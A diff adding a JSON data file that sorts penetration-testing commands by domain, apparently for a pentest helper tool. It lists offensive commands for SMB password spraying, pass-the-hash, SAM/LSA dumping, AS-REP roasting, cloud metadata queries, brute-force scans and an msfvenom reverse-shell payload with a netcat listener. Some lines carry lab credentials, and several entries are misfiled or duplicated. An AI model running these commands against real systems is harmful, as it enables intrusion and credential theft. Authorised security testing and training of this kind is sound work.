@@ -1,0 +1,148 @@
+{
+  "domains": [
+    {
+      "id": "ad",
+      "title": "Active Directory / SMB",
+      "keywords": [
+        "smb",
+        "ldap",
+        "kerberos",
+        "ntlm",
+        "domain",
+        "windows",
+        "445"
+      ],
+      "commands": [
+        "crackmapexec smb TARGET",
+        "impacket-GetNPUsers domain/ -usersfile users.txt -format hashcat",
+        "bloodhound-python -d domain -u user -p pass -c All",
+        "enum4linux -a TARGET",
+        "crackmapexec smb 10.10.10.100",
+        "nmap -p53,88,135,139,389,445,464,593,636,3268,3269,5985,65444 -sCV -A 10.10.11.35 -Pn",
+        "crackmapexec smb 10.10.11.35 --rid-brute -u anonymous -p ''",
+        "crackmapexec smb 10.10.11.35 -u rid2.txt -p 'aRt$Lp#7t*VQ!3'",
+        "crackmapexec smb <box-ip> -u maya -p \"m4y4ngs4ri\" --sam",
+        "crackmapexec smb 10.10.11.14 -u maya -p \"m4y4ngs4ri\" --sam",
+        "nmap -p53,80,88,135,139,389,445,464,593,636,3268,3269,5985,9389,47001 -sCV -A 10.10.11.108",
+        "crackmapexec smb solarlab.htb -u blake -p 'ThisCanB3typedeasily1@'",
+        "crackmapexec smb solarlab.htb -u Guest -p \"\" --shares",
+        "crackmapexec smb solarlab.htb -u anonymous -p '' --rid-brute",
+        "crackmapexec smb solarlab.htb -u blake -p pass.txt",
+        "crackmapexec smb 192.168.0.10-20 -u administrator -H <hash> -d <domain> --continue-on-success",
+        "crackmapexec smb 192.168.0.10-20 -u administrator -H <hash> -d <domain>",
+        "crackmapexec smb 192.168.0.10-20 -u administrator -H <hash> --local-auth --lsa",
+        "crackmapexec smb 192.168.0.10-20 -u administrator -p <password>",
+        "crackmapexec smb <IP> --shares -u <user> -p '<pass>'",
+        "nmap -sn 10.10.0.0/16",
+        "crackmapexec smb 192.168.0.20/24",
+        "nmap -sC -sV -A -Pn -T5 -p- <ip>",
+        "nmap -v -p 139,445 -oG smb.txt 10.11.1.1-254",
+        "nmap -sV -p 111 --script=rpcinfo 10.11.1.1-254",
+        "nmap -p 111 --script nfs* <IP>",
+        "nmap -n -sV --script \"ldap* and not brute\" <IP>",
+        "nmap --script ftp-* -p 21 <ip>",
+        "nmap --script rdp-ntlm-info,rdp-enum-encryption,rdp-vuln-ms12-020 -p 3389 -T4 <IP>",
+        "nmap --script pop3-capabilities,pop3-ntlm-info -sV -port <IP>",
+        "nmap -p25 --script smtp-commands,smtp-open-relay 10.10.10.10",
+        "nmap -p80 --script=http-enum <IP>",
+        "crackmapexec smb 172.16.5.5 -u avazquez -p Password123 --pass-pol",
+        "crackmapexec smb 172.16.5.5 --users",
+        "crackmapexec smb IP -u'' -p'' -M spider_plus",
+        "crackmapexec smb IP -u '' -p'' --shares"
+      ],
+      "vault_sources": [
+        "PENTEST_ALL",
+        "METHODOLOGY"
+      ]
+    },
+    {
+      "id": "cloud",
+      "title": "Cloud (AWS/Azure/GCP)",
+      "keywords": [
+        "aws",
+        "s3",
+        "azure",
+        "gcp",
+        "metadata",
+        "169.254",
+        "storage",
+        "bucket"
+      ],
+      "commands": [
+        "aws s3 ls s3://bucket-name --no-sign-request",
+        "curl http://169.254.169.254/latest/meta-data/",
+        "gcpbucketbrute -l wordlist.txt",
+        "az account list",
+        "[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program",
+        "nmap -p22,80 -sCV -A 10.10.11.34",
+        "nmap -p22,80 -sCV -A 10.10.11.18",
+        "nmap -sn -oG nmap_ping_sweep_results.txt 192.168.8.0/24",
+        "nmap -sn -oG nmap_ping_sweep_results.txt -iL cidrs.txt",
+        "nmap -nv -sS -sV -sC -Pn -oN nmap_tcp_results.txt -p- 192.168.8.0/24",
+        "nmap -nv -sS -sV -sC -Pn -oN nmap_tcp_results.txt -p- -iL cidrs.txt",
+        "nmap -nv -sU -sV -sC -Pn -oN nmap_udp_results.txt -p 53,67,68,69,88,123,135,137,138,139,161,162,389,445,500,514,631,1900,4500 192.168.8.0/24",
+        "nmap -nv -sU -sV -sC -Pn -oN nmap_udp_results.txt -p 53,67,68,69,88,123,135,137,138,139,161,162,389,445,500,514,631,1900,4500 -iL cidrs.txt",
+        "nmap -nv --script='mysql-brute' --script-args='userdb=\"users.txt\", passdb=\"rockyou.txt\"' 192.168.8.5 -p 3306",
+        "nmap -nv --script='dns-brute' --script-args='dns-brute.domain=\"somedomain.com\", dns-brute.hostlist=\"subdomains-top1mil.txt\"'",
+        "nmap -nv --script='ssl-heartbleed' -iL cidrs.txt",
+        "msfconsole -q",
+        "crackmapexec smb 172.16.5.5 -u avazquez -p Password123 --pass-pol",
+        "crackmapexec smb 172.16.5.5 --users"
+      ],
+      "vault_sources": [
+        "cybersecurity_cheatsheets"
+      ]
+    },
+    {
+      "id": "mobile",
+      "title": "Mobile API / thick client",
+      "keywords": [
+        "api",
+        "mobile",
+        "android",
+        "ios",
+        "jwt",
+        "graphql",
+        "oauth"
+      ],
+      "commands": [
+        "mobsfscan path/to/apk",
+        "frida -U -f com.app.pkg",
+        "objection -g com.app.pkg explore",
+        "testssl.sh https://api.target",
+        "nmap -sn -oG nmap_ping_sweep_results.txt 192.168.8.0/24",
+        "nmap -sn -oG nmap_ping_sweep_results.txt -iL cidrs.txt",
+        "nmap -nv -sS -sV -sC -Pn -oN nmap_tcp_results.txt -p- 192.168.8.0/24",
+        "nmap -nv -sS -sV -sC -Pn -oN nmap_tcp_results.txt -p- -iL cidrs.txt",
+        "nmap -nv -sU -sV -sC -Pn -oN nmap_udp_results.txt -p 53,67,68,69,88,123,135,137,138,139,161,162,389,445,500,514,631,1900,4500 192.168.8.0/24",
+        "nmap -nv -sU -sV -sC -Pn -oN nmap_udp_results.txt -p 53,67,68,69,88,123,135,137,138,139,161,162,389,445,500,514,631,1900,4500 -iL cidrs.txt",
+        "nmap -nv --script='mysql-brute' --script-args='userdb=\"users.txt\", passdb=\"rockyou.txt\"' 192.168.8.5 -p 3306",
+        "nmap -nv --script='dns-brute' --script-args='dns-brute.domain=\"somedomain.com\", dns-brute.hostlist=\"subdomains-top1mil.txt\"'",
+        "nmap -nv --script='ssl-heartbleed' -iL cidrs.txt",
+        "msfconsole -q"
+      ],
+      "vault_sources": [
+        "HTB ACADEMY"
+      ]
+    },
+    {
+      "id": "shell",
+      "title": "Post-exploitation / shell",
+      "keywords": [
+        "rce",
+        "command injection",
+        "upload",
+        "webshell",
+        "reverse"
+      ],
+      "commands": [
+        "msfvenom -p linux/x64/shell_reverse_tcp LHOST= LPORT= -f elf",
+        "msfconsole -q -x 'use exploit/...; set payload...; run'",
+        "rlwrap nc -lvnp 4444"
+      ],
+      "vault_sources": [
+        "machine_commands.json"
+      ]
+    }
+  ]
+}
